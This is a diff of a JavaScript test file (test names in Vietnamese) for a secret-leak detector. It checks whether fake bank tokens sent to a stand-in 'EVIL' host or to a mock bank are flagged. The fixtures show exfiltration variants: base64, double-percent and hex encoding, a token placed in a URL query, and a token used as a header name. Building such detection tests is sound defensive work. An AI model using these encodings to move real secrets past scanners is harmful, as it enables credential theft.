@@ -111,14 +111,15 @@ test('review #114: một đoạn base64 liền 8 MB không ném lỗi, khóa ở
   assert.deepEqual(await names(req(EVIL, 'POST', '/collect', dirty)), ['BANK_TOKEN']);
 });
 
-test('khóa giả đi đúng host của nó: không rò', async () => {
+test('khóa giả đi đúng host trong body/header: không rò; đưa vào URL query: rò', async () => {
   assert.deepEqual(await names(req('mock-bank', 'POST', '/transfer', { token: b64(FAKE) })), []);
-  assert.deepEqual(await names(req('mock-bank', 'GET', `/balance?t=${b64url(FAKE)}`)), []);
+  assert.deepEqual(await names(req('mock-bank', 'GET', `/balance?t=${b64url(FAKE)}`)), ['BANK_TOKEN']);
 });
 
-test('A4: khóa giả làm tên header, %xx hai lớp → rò', async () => {
+test('A4: khóa giả làm tên header, %xx hai lớp, hex encode → rò', async () => {
   assert.deepEqual(await names(req(EVIL, 'GET', '/x', '', { [FAKE.toLowerCase()]: '1' })), ['?']);
   assert.deepEqual(await names(req(EVIL, 'GET', `/x?k=${encodeURIComponent(encodeURIComponent(FAKE))}`)), ['BANK_TOKEN']);
+  assert.deepEqual(await names(req(EVIL, 'POST', '/collect', Buffer.from(FAKE, 'utf8').toString('hex'))), ['BANK_TOKEN']);
 });
 
 test('mẫu gitleaks: khóa AWS/private key lạ tới host lạ → rò; khóa GitHub tới GitHub → không', async () => {
